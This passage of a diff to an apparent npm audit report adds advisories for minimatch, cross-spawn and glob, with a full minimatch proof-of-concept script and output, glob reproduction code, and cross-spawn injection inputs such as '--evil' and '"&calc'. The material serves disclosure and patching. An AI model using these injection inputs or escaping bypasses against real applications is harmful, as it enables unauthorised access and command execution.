brace-expansion 5.0.3 is not affected and with 5.0.4 is affected; 9.0.6 with 5.0.2 is not affected; 7.4.0 with 2.0.1 is affected. Each of the 27 brace-expansion releases that minimatch 7.4.0 to 11.0.5 can resolve (2.0.0 to 2.1.7, 4.0.0, 4.0.1, 5.0.2 to 5.0.12, and `@isaacs/brace-expansion` 5.0.0 and 5.0.1) was also fed `x\\\\\\*.{js,ts}` directly, with the results listed above. No minimatch release declares brace-expansion 3.x, so 3.0.0 to 3.0.9 were not tested.\n\n## Credits\n\nReported by: agntflw\n\n### Proof of concept\n\nSetup: `npm i minimatch@11.0.5`, save the script as `poc.js` in the same directory, then run `node poc.js`. The script has no other dependencies.\n\n```js\n// PoC: minimatch.escape() output that does not match only the literal input.\n// Setup: npm i minimatch@11.0.5   Run: node poc.js\n'use strict'\nconst { minimatch, escape, braceExpand } = require('minimatch')\nconst version = require('minimatch/package.json').version\nconst braceVersion = require('brace-expansion/package.json').version\nconsole.log('minimatch ' + version + ', brace-expansion ' + braceVersion)\n\n// Long inputs are printed as a short form.\nconst PUA = Array.from({ length: 0xf8ff - 0xe000 + 1 }, (_, i) =>\n  String.fromCharCode(0xe000 + i)).join('')\nconst show = s => JSON.stringify(s.split(PUA).join('<U+E000..U+F8FF>'))\n\nlet failures = 0\nfunction check(n, title, user, pattern, opts, cases) {\n  console.log('\\n[' + n + '] ' + title)\n  console.log('    user input : ' + show(user))\n  console.log('    options    : ' + JSON.stringify(opts))\n  console.log('    pattern    : ' + show(pattern))\n  for (const [path, expected] of cases) {\n    const actual = minimatch(path, pattern, opts)\n    const ok = actual === expected\n    if (!ok) failures++\n    console.log('    ' + (ok ? 'ok  ' : 'FAIL') + ' match(' + show(path) +\n      ') expected=' + expected + ' actual=' + actual)\n  }\n}\n\n// 1. Leading '!' is not escaped; the pattern is negated.\n{\n  const user = '!secret.txt'\n  check(1, \"leading '!' becomes negation\", user, escape(user), {}, [\n    ['!secret.txt', true],\n    ['passwd', false],\n    ['.env.production', false],\n  ])\n  const w = { windowsPathsNoEscape: true }\n  check('1w', \"leading '!' becomes negation (windowsPathsNoEscape)\", user,\n    escape(user, w), w, [\n      ['!secret.txt', true],\n      ['passwd', false],\n    ])\n}\n\n// 2. Leading '#' is not escaped; the pattern is a comment.\n{\n  const user = '#notes.md'\n  check(2, \"leading '#' becomes a comment\", user, escape(user), {}, [\n    ['#notes.md', true],\n  ])\n  const w = { windowsPathsNoEscape: true }\n  check('2w', \"leading '#' becomes a comment (windowsPathsNoEscape)\", user,\n    escape(user, w), w, [\n      ['#notes.md', true],\n    ])\n}\n\n// 3. Escaped backslash is collapsed by brace expansion; '*' becomes live.\n{\n  const user = 'x\\\\*' // three characters: x, backslash, star\n  const pattern = escape(user) + '.{js,ts}'\n  check(3, 'escaped backslash collapsed by a caller-added brace group', user,\n    pattern, {}, [\n      ['x\\\\*.js', true],\n      ['x\\\\anything.js', false],\n    ])\n  console.log('    braceExpand: ' + JSON.stringify(braceExpand(pattern)))\n\n  // 3b. Default options leave braces unescaped, so the user text itself\n  // can supply the brace group. The caller appends nothing.\n  const user3b = 'x\\\\*{,}'\n  const p3b = escape(user3b)\n  check('3b', 'escaped backslash collapsed by a user-supplied brace group',\n    user3b, p3b, {}, [\n      ['x\\\\anything', false],\n    ])\n  console.log('    braceExpand: ' + JSON.stringify(braceExpand(p3b)))\n\n  const control = escape(user) + '.js'\n  check('3c', 'control: same input, no brace group', user, control, {}, [\n    ['x\\\\*.js', true],\n    ['x\\\\anything.js', false],\n  ])\n}\n\n// 4. windowsPathsNoEscape + magicalBraces: '[{]' and '[}]' are split by\n// brace expansion.\n{\n  const opts = { windowsPathsNoEscape: true, magicalBraces: true }\n  const user = 'x{a,b}'\n  const pattern = escape(user, opts)\n  check(4, 'windowsPathsNoEscape + magicalBraces: class-wrapped braces expanded',\n    user, pattern, opts, [\n      ['x{a,b}', true],\n      ['xa', false],\n    ])\n  console.log('    braceExpand: ' + JSON.stringify(braceExpand(pattern, opts)))\n  const p4b = pattern + '.{js,ts}'\n  check('4b', 'same, with a caller-added brace group', user, p4b, opts, [\n    ['x{a,b}.js', true],\n    ['xa.js', false],\n  ])\n}\n\n// P. Private-use characters in the user text. A fix that picks sentinel\n// characters from U+E000..U+F8FF must not fall back to the unprotected\n// expansion when the input contains all of them.\n{\n  const user = 'x\\\\*' + PUA\n  const pattern = escape(user) + '.{js,ts}'\n  check('P3', 'behavior 3 with every U+E000..U+F8FF character in the input',\n    user, pattern, {}, [\n      ['x\\\\*' + PUA + '.js', true],\n      ['x\\\\ZZZ' + PUA + '.js', false],\n    ])\n  const opts = { windowsPathsNoEscape: true, magicalBraces: true }\n  const user4 = '{q,b}' + PUA\n  check('P4', 'behavior 4 with every U+E000..U+F8FF character in the input',\n    user4, escape(user4, opts), opts, [\n      ['{q,b}' + PUA, true],\n      ['b' + PUA, false],\n    ])\n}\n\nconsole.log('\\n' + (failures ? failures + ' assertion(s) failed: escape() output did not match only the literal input.' : 'all assertions passed'))\n```\n\nOutput on macOS, Node.js v24.2.0, minimatch 11.0.5, brace-expansion 5.0.12:\n\n```text\n$ node poc.js\nminimatch 11.0.5, brace-expansion 5.0.12\n\n[1] leading '!' becomes negation\n    user input : \"!secret.txt\"\n    options    : {}\n    pattern    : \"!secret.txt\"\n    ok   match(\"!secret.txt\") expected=true actual=true\n    FAIL match(\"passwd\") expected=false actual=true\n    FAIL match(\".env.production\") expected=false actual=true\n\n[1w] leading '!' becomes negation (windowsPathsNoEscape)\n    user input : \"!secret.txt\"\n    options    : {\"windowsPathsNoEscape\":true}\n    pattern    : \"!secret.txt\"\n    ok   match(\"!secret.txt\") expected=true actual=true\n    FAIL match(\"passwd\") expected=false actual=true\n\n[2] leading '#' becomes a comment\n    user input : \"#notes.md\"\n    options    : {}\n    pattern    : \"#notes.md\"\n    FAIL match(\"#notes.md\") expected=true actual=false\n\n[2w] leading '#' becomes a comment (windowsPathsNoEscape)\n    user input : \"#notes.md\"\n    options    : {\"windowsPathsNoEscape\":true}\n    pattern    : \"#notes.md\"\n    FAIL match(\"#notes.md\") expected=true actual=false\n\n[3] escaped backslash collapsed by a caller-added brace group\n    user input : \"x\\\\*\"\n    options    : {}\n    pattern    : \"x\\\\\\\\\\\\*.{js,ts}\"\n    ok   match(\"x\\\\*.js\") expected=true actual=true\n    FAIL match(\"x\\\\anything.js\") expected=false actual=true\n    braceExpand: [\"x\\\\\\\\*.js\",\"x\\\\\\\\*.ts\"]\n\n[3b] escaped backslash collapsed by a user-supplied brace group\n    user input : \"x\\\\*{,}\"\n    options    : {}\n    pattern    : \"x\\\\\\\\\\\\*{,}\"\n    FAIL match(\"x\\\\anything\") expected=false actual=true\n    braceExpand: [\"x\\\\\\\\*\",\"x\\\\\\\\*\"]\n\n[3c] control: same input, no brace group\n    user input : \"x\\\\*\"\n    options    : {}\n    pattern    : \"x\\\\\\\\\\\\*.js\"\n    ok   match(\"x\\\\*.js\") expected=true actual=true\n    ok   match(\"x\\\\anything.js\") expected=false actual=false\n\n[4] windowsPathsNoEscape + magicalBraces: class-wrapped braces expanded\n    user input : \"x{a,b}\"\n    options    : {\"windowsPathsNoEscape\":true,\"magicalBraces\":true}\n    pattern    : \"x[{]a,b[}]\"\n    FAIL match(\"x{a,b}\") expected=true actual=false\n    FAIL match(\"xa\") expected=false actual=true\n    braceExpand: [\"x[]a]\",\"x[b[]\"]\n\n[4b] same, with a caller-added brace group\n    user input : \"x{a,b}\"\n    options    : {\"windowsPathsNoEscape\":true,\"magicalBraces\":true}\n    pattern    : \"x[{]a,b[}].{js,ts}\"\n    FAIL match(\"x{a,b}.js\") expected=true actual=false\n    FAIL match(\"xa.js\") expected=false actual=true\n\n[P3] behavior 3 with every U+E000..U+F8FF character in the input\n    user input : \"x\\\\*<U+E000..U+F8FF>\"\n    options    : {}\n    pattern    : \"x\\\\\\\\\\\\*<U+E000..U+F8FF>.{js,ts}\"\n    ok   match(\"x\\\\*<U+E000..U+F8FF>.js\") expected=true actual=true\n    FAIL match(\"x\\\\ZZZ<U+E000..U+F8FF>.js\") expected=false actual=true\n\n[P4] behavior 4 with every U+E000..U+F8FF character in the input\n    user input : \"{q,b}<U+E000..U+F8FF>\"\n    options    : {\"windowsPathsNoEscape\":true,\"magicalBraces\":true}\n    pattern    : \"[{]q,b[}]<U+E000..U+F8FF>\"\n    FAIL match(\"{q,b}<U+E000..U+F8FF>\") expected=true actual=false\n    FAIL match(\"b<U+E000..U+F8FF>\") expected=false actual=true\n\n14 assertion(s) failed: escape() output did not match only the literal input.\n```\n\nNotes on the output:\n- In checks 1 and 1w, `!secret.txt` matches itself only because the negated pattern excludes `secret.txt`, not `!secret.txt`. `passwd` shows the negation.\n- The script has 11 numbered checks (1, 1w, 2, 2w, 3, 3b, 3c, 4, 4b, P3, P4). Each check makes one or more match assertions. The final line counts failed assertions, not checks: on 11.0.5, 14 assertions fail across 10 checks.\n- Check 3c is the control. The same escaped text without a brace group behaves correctly.\n- Checks P3 and P4 put every character from U+E000 to U+F8FF (6400 characters) into the user text. They exist to test fixes that pick sentinel characters from that range. On 11.0.5 they fail the same way as checks 3 and 4.\n\n### Impact\n\nThe impact depends on how the application uses the result. The precondition for every case is an application that passes user-controlled text through `escape()` and uses the resulting pattern for an access, filter, or exclusion decision. Each case below follows that pattern.\n\n1. **Leading `!`, allowlist.** A file-sharing feature builds an allow pattern per shared file: `allow.push(escape(fileName))`, then grants access when `minimatch(requestedPath, p)` is true for any `p`. A tenant uploads a file named `!a.txt` and shares it. The share grants access to every path except `a.txt`, including other files in the same scope. If the list is a denylist instead, the same file name blocks every other path.\n2. **Leading `#`, denylist or ignore list.** A backup or publish step excludes user-selected files: `exclude.push(escape(name))`. A file named `#secret#` (the Emacs autosave naming scheme) or `#notes.md` is never excluded and is uploaded or published. No error is reported.\n3. **Backslash plus brace group, allowlist.** An application allows a user-selected base name with known extensions: `escape(name) + '.{js,ts}'`. On POSIX, `\\` is a legal file name character. A user who can create a file named `x\\*` gets a pattern that matches any file in that directory whose name starts with `x\\` and ends in `.js` or `.ts`. With default options the application does not need to add a brace group: the name `x\\*{,}` alone gives a pattern that matches any name that starts with `x\\`. The over-match is limited to one path segment, to the user's chosen prefix, and to names that contain a literal backslash.\n4. **`windowsPathsNoEscape` + `magicalBraces`.** An application on Windows escapes names with both options so braces are literal. The name `report{draft,final}.docx` becomes `report[{]draft,final[}].docx`, which expands to `report[]draft].docx` and `report[final[].docx`. That pattern matches any name made of `report`, one character from `]draft` or `final[`, and `.docx` (for example `reportd.docx`, `reporta.docx`, `report].docx`, `report[.docx`). It does not match `report{draft,final}.docx`. For the input `{secret,b}` the pattern matches any one-character name from `]secret` or `b[` (for example `b`, `[`, `]`, `s`), and does not match `{secret,b}` or `secret`. A denylist entry silently fails to block the file. An allowlist entry admits unrelated names.\n\nThis is not remote code execution and not a denial of service. It is an integrity and confidentiality issue in security decisions that rely on `escape()`.\n\nWorkarounds until a fix ships (each measured on 11.0.5):\n- Behaviors 1 and 2: pass `{ nonegate: true, nocomment: true }` when matching escaped patterns. With `nonegate`, `escape('!secret.txt')` matches `!secret.txt` and not `passwd`. With `nocomment`, `escape('#notes.md')` matches `#notes.md`. This covers both modes.\n- Behavior 3: do not combine escaped text with a brace group, and use `{ magicalBraces: true }` so user braces are escaped. Passing `nobrace: true` stops the over-match (`x\\anything.js` no longer matches), but the caller's brace group then becomes literal: `x\\*.js` no longer matches either, and only `x\\*.{js,ts}` does. Expand the group in application code instead.\n- Behavior 4: pass `nobrace: true` when matching. With `{ windowsPathsNoEscape: true, magicalBraces: true, nobrace: true }`, `x[{]a,b[}]` matches `x{a,b}` and not `xa`. On POSIX, `{ magicalBraces: true }` without `windowsPathsNoEscape` gives `x\\{a,b\\}`, which matches only the literal. Dropping `magicalBraces` does not help: `escape('x{a,b}', { windowsPathsNoEscape: true })` returns `x{a,b}`, which matches `xa` and not the literal.",
+      "reported_by": null,
+      "title": "minimatch: minimatch.escape() output matches more or less than the literal input",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-140006"
+      ],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "minimatch",
+      "vulnerable_versions": ">=7.4.0 <=11.0.7",
+      "github_advisory_id": "GHSA-c859-jr93-m5j4",
+      "recommendation": "Upgrade to version 11.0.8 or later",
+      "patched_versions": ">=11.0.8",
+      "updated": "2026-12-01T18:06:48.000Z",
+      "cvss": {
+        "score": 5.4,
+        "vectorString": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:L/A:N"
+      },
+      "cwe": [
+        "CWE-116"
+      ],
+      "url": "https://github.com/advisories/GHSA-c859-jr93-m5j4"
+    },
+    "1251546": {
+      "findings": [
+        {
+          "version": "7.0.6",
+          "paths": []
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/moxystudio/node-cross-spawn/security/advisories/GHSA-m6qr-m48x-3xhh\n- https://nvd.nist.gov/vuln/detail/CVE-2026-137198\n- https://github.com/moxystudio/node-cross-spawn/issues/188\n- https://github.com/moxystudio/node-cross-spawn/pull/160\n- https://github.com/moxystudio/node-cross-spawn/pull/162\n- https://github.com/moxystudio/node-cross-spawn/pull/191\n- https://github.com/moxystudio/node-cross-spawn/pull/192\n- https://github.com/moxystudio/node-cross-spawn/commit/1b71aa519a2e4f97d1f3ee27f0e2fc24ba17cf1a\n- https://github.com/moxystudio/node-cross-spawn/commit/244ffeaa8473de0080c93ebbf779bb953b94114b\n- https://github.com/moxystudio/node-cross-spawn/releases/tag/v6.0.7\n- https://github.com/moxystudio/node-cross-spawn/releases/tag/v7.1.0\n- https://github.com/advisories/GHSA-m6qr-m48x-3xhh",
+      "created": "2026-12-04T00:14:09.000Z",
+      "id": 1251546,
+      "npm_advisory_id": null,
+      "overview": "### Impact\n\nOn Windows, when `cross-spawn` runs a command through `cmd.exe`, it quotes each argument and doubles the backslashes that precede a double quote or the end of the argument, so that they aren't taken as escaping the quote.\n\nSince `7.0.4`, `7.0.5` and `6.0.6`, which changed the regular expressions to fix a ReDoS vulnerability (GHSA-3xgq-45jj-v275), backslash runs weren't doubled correctly: `7.0.4` didn't double them at all, and `7.0.5`, `7.0.6` and `6.0.6` added only one backslash to each run. An argument with two or more backslashes before a double quote, or at its end, had its closing quote escaped, which let it split into extra arguments or swallow the next ones:\n\n```js\nconst spawn = require('cross-spawn');\n\n// On Windows, the program received two arguments: `x\\\\` and `--evil`\nspawn.sync('foo.cmd', ['x\\\\\\\\\" --evil']);\n```\n\nThe caller can't tell: the command still exits successfully and nothing is written to stderr. Even an ordinary directory path such as `C:\\some\\dir\\\\` makes the caller's following arguments disappear.\n\nApplications are affected if they pass untrusted input as arguments to a command that runs through `cmd.exe` on Windows, which includes every npm cmd-shim in `node_modules/.bin`. The impact depends on the program: one that accepts extra arguments may act on the injected ones, e.g. a tool called with `--check` receiving an injected `--write`, while one that rejects an unexpected argument fails instead. This doesn't allow running other commands. Other platforms aren't affected.\n\n### Patches\n\nThis is fixed in `7.1.0` and `6.0.7`, which escape backslashes with a loop that handles any number of them in linear time.\n\n### Workarounds\n\nValidate untrusted input so that only a safe subset is allowed.\n\n### Credits\n\nMOXY Studio thanks Duong Bui Thai ([LinkedIn](https://www.linkedin.com/in/thaiducng/)) for privately reporting this vulnerability, and both @trackoor and @ogffx for independently reporting and fixing it in #188 and #190.",
+      "reported_by": null,
+      "title": "cross-spawn: Argument injection on Windows via backslashes before a double quote",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-137198"
+      ],
+      "access": "public",
+      "severity": "high",
+      "module_name": "cross-spawn",
+      "vulnerable_versions": ">=7.0.4 <7.1.0",
+      "github_advisory_id": "GHSA-m6qr-m48x-3xhh",
+      "recommendation": "Upgrade to version 7.1.0 or later",
+      "patched_versions": ">=7.1.0",
+      "updated": "2026-12-04T00:14:11.000Z",
+      "cvss": {
+        "score": 0,
+        "vectorString": null
+      },
+      "cwe": [
+        "CWE-88"
+      ],
+      "url": "https://github.com/advisories/GHSA-m6qr-m48x-3xhh"
+    },
+    "1251581": {
+      "findings": [
+        {
+          "version": "7.0.6",
+          "paths": []
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/moxystudio/node-cross-spawn/security/advisories/GHSA-w3gc-668g-rf8f\n- https://nvd.nist.gov/vuln/detail/CVE-2026-137197\n- https://github.com/moxystudio/node-cross-spawn/pull/196\n- https://github.com/moxystudio/node-cross-spawn/pull/197\n- https://github.com/moxystudio/node-cross-spawn/commit/4a15965b05415e9f817315206771b25558804b16\n- https://github.com/moxystudio/node-cross-spawn/commit/d0ead352a7380492cbb0f6548fa86f19448323c9\n- https://github.com/moxystudio/node-cross-spawn/releases/tag/v6.0.8\n- https://github.com/moxystudio/node-cross-spawn/releases/tag/v7.1.1\n- https://github.com/advisories/GHSA-w3gc-668g-rf8f",
+      "created": "2026-12-04T19:52:52.000Z",
+      "id": 1251581,
+      "npm_advisory_id": null,
+      "overview": "### Impact\n\nOn Windows, cross-spawn runs commands that aren't executables, such as batch files (`.bat` and `.cmd`), through `cmd.exe`, and escapes their arguments for it. Batch files need a stricter escaping, because `cmd.exe` parses their arguments a second time. 7.1.0 and 6.0.7 fixed that escaping ([GHSA-ghv9-86vm-4v8m](https://github.com/moxystudio/node-cross-spawn/security/advisories/GHSA-ghv9-86vm-4v8m)), but it only applies when cross-spawn detects that the command is a batch file.\n\nThe detection could be bypassed when the command isn't written as a plain program name or path, while `cmd.exe` still runs a batch file:\n\n- the command contains double quotes, e.g. `spawn('\"tool.bat\"', args)` or `spawn('\"tool\"', args)`;\n- the command contains a space, tab, `,`, `;` or `=`, where `cmd.exe` ends the command name, e.g. `spawn('npm install', args)`, which runs `npm.cmd`;\n- the command ends with a tab or other whitespace;\n- the `PATHEXT` passed in `options.env` makes `cmd.exe` find a batch file that the parent's `PATHEXT` doesn't.\n\nIn those cases the arguments were escaped for a regular program, and an argument such as `\"&calc` could run arbitrary commands.\n\nApplications are affected if they run on Windows, pass a command in one of these forms, and pass untrusted input as arguments.\n\n### Patches\n\nFixed in 7.1.1 and 6.0.8. The command is now always quoted when it runs through `cmd.exe`, so `cmd.exe` treats it as a single name. Double quotes are removed from it first, since Windows file names can't contain them, and it's looked up with the child's `PATHEXT`. As a consequence, the command must be the name or path of a single program, as documented: `spawn('npm install')` now fails with `ENOENT`, like on other platforms.\n\nVersions before 6.0.0 are not maintained and won't be fixed. Upgrade to 7.1.1, or force it with `overrides` in `package.json`.\n\n### Workarounds\n\nPass the program as the command and its arguments in `args`, without quotes, e.g. `spawn('npm', ['install', ...])`, and don't set `PATHEXT` in `options.env`.",
+      "reported_by": null,
+      "title": "cross-spawn: Command injection on Windows when the command is not a plain program name or path",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-137197"
+      ],
+      "access": "public",
+      "severity": "high",
+      "module_name": "cross-spawn",
+      "vulnerable_versions": ">=7.0.0 <7.1.1",
+      "github_advisory_id": "GHSA-w3gc-668g-rf8f",
+      "recommendation": "Upgrade to version 7.1.1 or later",
+      "patched_versions": ">=7.1.1",
+      "updated": "2026-12-04T19:52:52.000Z",
+      "cvss": {
+        "score": 8.1,
+        "vectorString": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H"
+      },
+      "cwe": [
+        "CWE-78"
+      ],
+      "url": "https://github.com/advisories/GHSA-w3gc-668g-rf8f"
+    },
+    "1251594": {
+      "findings": [
+        {
+          "version": "10.4.5",
+          "paths": []
+        },
+        {
+          "version": "7.2.3",
+          "paths": []
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/isaacs/node-glob/security/advisories/GHSA-c6wh-w8c3-cv3g\n- https://nvd.nist.gov/vuln/detail/CVE-2026-144291\n- https://github.com/isaacs/node-glob/commit/17cb20749bc65a64ec44d40de2736cc587564866\n- https://github.com/isaacs/node-glob/releases/tag/v14.0.6\n- https://github.com/advisories/GHSA-c6wh-w8c3-cv3g",
+      "created": "2026-12-04T21:47:55.000Z",
+      "id": 1251594,
+      "npm_advisory_id": null,
+      "overview": "### Summary\n\n`glob`'s `ignore` option composes an absolute ignore pattern by pasting the\nresolved `root`/`cwd` path into a glob *string*, then re-parsing that string\nwith `minimatch`. The path is escaped with `minimatch`'s `escape()`, but\n`escape()` only escapes `{` and `}` when `magicalBraces` is enabled — which\n`glob` does not do. A root path containing braces is therefore brace-expanded\nduring re-parsing, and the resulting ignore pattern no longer matches the real\npath. The exclusion is silently dropped and the excluded file is returned.\n\n### Root cause\n\n`src/ignore.ts:84-88`\n\n```ts\nconst slashRoot = cwd?.resolve(root ?? '/').fullpath() ?? '/'\nthis.slashRoot = escape(\n  slashRoot.replace(/\\\\/g, '/').replace(/\\/$/, ''),\n  { windowsPathsNoEscape },        // <-- no `magicalBraces`\n)\n```\n\n`src/ignore.ts:121-125`\n\n```ts\nconst glob =\n  p.root() === '/' ?\n    `${this.slashRoot}/${p.rest()?.globString() ?? ''}`\n  : p.globString()\nconst m = new Minimatch(glob, this.mmopts)   // <-- brace expansion happens here\n```\n\nThe composed string is parsed as a glob, so `{7,8}` becomes two alternatives.\n\n### Why this is a vulnerability and not a cosmetic issue\n\nThe `root` option exists precisely so that absolute patterns and absolute\nignore rules are anchored at a chosen directory. The two code paths handle\n`root` differently:\n\n| path | `root` handling | braces in root |\n|---|---|---|\n| pattern (`src/processor.ts`) | `t.resolve(this.opts.root)` — **path resolution** | works correctly |\n| ignore (`src/ignore.ts`) | pasted into a **glob string** | silently broken |\n\nSo the *pattern* still finds the file at the literal path, while the *ignore*\nrule that was supposed to exclude it stops matching. The caller asked for\n`ignore: ['/skip.log']` anchored at `root` and did not get it.\n\n### Impact\n\n`ignore` is routinely used to exclude secrets, credentials, lockfiles, build\nartifacts, or tenant-scoped paths. When the rule is dropped, those files are\nreturned to the caller instead.\n\nThe trigger is the *path*, not the ignore pattern, so it is reachable when the\nroot/cwd path is derived from externally supplied data (tenant id, project\nname, upload directory, archive extraction path).\n\n### Reproduction\n\n```js\nimport { Volume, createFsFromVolume } from 'memfs'\nimport { glob } from 'glob'\n\nconst vol = new Volume()\nconst fs = createFsFromVolume(vol)\nvol.fromJSON({\n  '/root{7,8}/keep.txt': 'x',\n  '/root{7,8}/skip.log': 'x',\n})\n\nconst res = await glob('*', {\n  cwd: '/root{7,8}',\n  root: '/root{7,8}',\n  fs,\n  ignore: ['/skip.log'],\n  platform: 'posix',\n})\n\nconsole.log(res)   // [ 'keep.txt', 'skip.log' ]  <-- skip.log should be ignored\n```\n\nControl with a plain root path:\n\n```js\nvol.fromJSON({ '/root/keep.txt': 'x', '/root/skip.log': 'x' })\nawait glob('*', {\n  cwd: '/root', root: '/root', fs, ignore: ['/skip.log'], platform: 'posix',\n})\n// [ 'keep.txt' ]  <-- ignore correctly enforced\n```\n\n### Mechanism proof\n\n```js\nconst { Ignore } = await import('glob')\nconst { PathScurryPosix } = await import('path-scurry')\n\nconst ig = new Ignore(['/skip.log'], { platform: 'posix', root: '/root{7,8}' }, scurry.cwd)\nig.slashRoot                    // \"/root{7,8}\"\nig.absolute[0].set              // [['', 'root7', 'skip.log'], ['', 'root8', 'skip.log']]\nig.absolute[0].match('/root{7,8}/skip.log')  // false  <-- the real path\nig.absolute[0].match('/root7/skip.log')      // true   <-- a path that does not exist\n```\n\n## Fix\n\nBoth issues are in `src/ignore.ts`. A minimal change closes them:\n\n```diff\n     this.mmopts = {\n+      braceExpandMax: 10_000,\n       dot: true,\n       nobrace,\n       nocase,\n@@\n     this.slashRoot = escape(\n       slashRoot.replace(/\\\\/g, '/').replace(/\\/$/, ''),\n-      { windowsPathsNoEscape },\n+      { magicalBraces: true, windowsPathsNoEscape },\n     )\n```\n\n- `magicalBraces: true` makes `escape()` escape `{` and `}` as well, so the\n  composed path stays literal and is not brace-expanded on re-parse.\n- `braceExpandMax: 10_000` makes the ignore path use the same limit as the\n  pattern path.\n\nVerified: with this patch the ignore matcher becomes\n`[['', 'root{7,8}', 'skip.log']]` (one row, literal), matches\n`/root{7,8}/skip.log`, and the amplified ignore payload is rejected with the\nsame error as the pattern path.\n\nRegression tests are in `test/ignore-braces.ts`; they fail against the\nunpatched source and pass with the patch. The existing suite\n(`test/ignore.ts`, `test/custom-ignore.ts`, `test/ignore-root.ts`,\n`test/pattern.ts`, `test/root.ts`, `test/absolute.ts`) remains green: 167/167.\n\nTested on published `glob@14.0.4` (current HEAD f26bdac). Earlier versions not checked. Fixed in: 14.0.6\n\n### Related hardening (same file)\n`src/ignore.ts:71-83` builds `mmopts` without `braceExpandMax`, while the pattern path sets `braceExpandMax: 10_000` (`src/glob.ts:528`). Ignore patterns therefore fall back to minimatch's 100_000 default. The patch above already includes this one-line change.",
+      "reported_by": null,
+      "title": "Glob: Absolute `ignore` pattern silently bypassed when `root`/`cwd` path contains braces",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-144291"
+      ],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "glob",
+      "vulnerable_versions": "<=14.0.5",
+      "github_advisory_id": "GHSA-c6wh-w8c3-cv3g",
+      "recommendation": "Upgrade to version 14.0.6 or later",
+      "patched_versions": ">=14.0.6",
+      "updated": "2026-12-04T21:47:58.000Z",
+      "cvss": {
+        "score": 0,
+        "vectorString": null
+      },
+      "cwe": [
+        "CWE-20",
+        "CWE-693"
+      ],
+      "url": "https://github.com/advisories/GHSA-c6wh-w8c3-cv3g"
     }
   },
   "muted": [],
@@ -5033,9 +5329,9 @@
     "vulnerabilities": {
       "info": 0,
       "low": 7,
-      "moderate": 38,
-      "high": 60,
-      "critical": 5
+      "moderate": 42,
+      "high": 63,
+      "critical": 6
     },
     "dependencies": 1073,
     "devDependencies": 0,
